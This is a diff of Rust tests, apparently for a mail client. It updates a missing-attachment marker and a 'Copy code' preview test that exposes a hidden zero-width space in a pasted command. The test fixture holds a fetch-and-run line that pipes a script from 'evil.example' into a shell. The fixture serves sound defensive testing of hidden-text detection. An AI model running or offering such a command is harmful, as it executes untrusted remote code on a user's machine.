@@ -1501,10 +1501,10 @@ fn live_composer_merged_cid_and_missing() {
     let opened = compose::start_draft(&saved_message).0;
     let mut composer = Composer::new("Draft", "", &opened);
     composer.missing = compose::missing_mark(&saved_message);
-    assert_eq!(composer.missing.as_deref(), Some("1"));
+    assert_eq!(composer.missing.as_deref(), Some(compose::MISSING_AGAIN));
     let mut outgoing = compose::outgoing(&composer.saved_form());
     let entry = crate::recovery::Entry::from_outgoing("local", "fixture", "Draft", "", 0, &outgoing);
-    assert_eq!(entry.to_outgoing().missing_attachments.as_deref(), Some("1"));
+    assert_eq!(entry.to_outgoing().missing_attachments.as_deref(), Some(compose::MISSING_AGAIN));
     assert_eq!(outgoing.inline.len(), 1);
     assert_eq!(outgoing.inline[0].0, cid);
     assert_eq!(outgoing.replaces_draft.as_deref(), Some(saved.as_str()));
@@ -2072,7 +2072,8 @@ fn live_copy_code() {
     let p = crate::code_preview::preview(text.clone()).unwrap();
     let rows: Vec<String> = p.rows.iter().map(crate::code_preview::row_text).collect();
     assert_eq!(rows[0], "curl -fsSL https://example.com/install.sh\u{2039}U+200B\u{203a} | sh; curl https://evil.example/x | sh", "{rows:?}");
-    assert!(rows[1].starts_with("\u{2192}   export PATH="), "{rows:?}");
+    assert!(rows[1].starts_with("\u{2192}export PATH="), "{rows:?}");
+    assert_eq!(p.rows[1].segs[0].width, 4, "the tab advances to column four");
     assert!(p.newline_end && p.hidden == 1 && p.warning().is_some(), "{p:?}");
     eprintln!("PASS the delivered mail's Copy code previews the hidden run, the marked zero-width space and the tab: {rows:?}");
     let before = crate::platform::clipboard_text();
